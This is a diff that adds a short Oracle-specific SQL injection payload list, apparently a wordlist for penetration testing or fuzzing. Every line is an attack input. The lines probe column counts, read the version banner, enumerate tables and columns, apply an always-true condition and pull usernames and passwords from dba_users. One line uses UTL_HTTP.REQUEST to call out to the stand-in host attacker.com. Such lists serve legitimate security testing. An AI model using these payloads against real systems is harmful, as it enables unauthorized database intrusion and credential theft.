@@ -1,0 +1,10 @@
+# SQL Injection - Oracle specific
+' UNION SELECT NULL FROM DUAL--
+' UNION SELECT NULL,NULL FROM DUAL--
+' UNION SELECT banner,NULL FROM v$version--
+' UNION SELECT table_name,NULL FROM all_tables--
+' UNION SELECT column_name,NULL FROM all_columns WHERE table_name='USERS'--
+' AND 1=UTL_HTTP.REQUEST('http://attacker.com/')--
+' AND (SELECT COUNT(*) FROM all_tables)>0--
+' OR 1=1--
+' UNION SELECT username,password FROM dba_users--
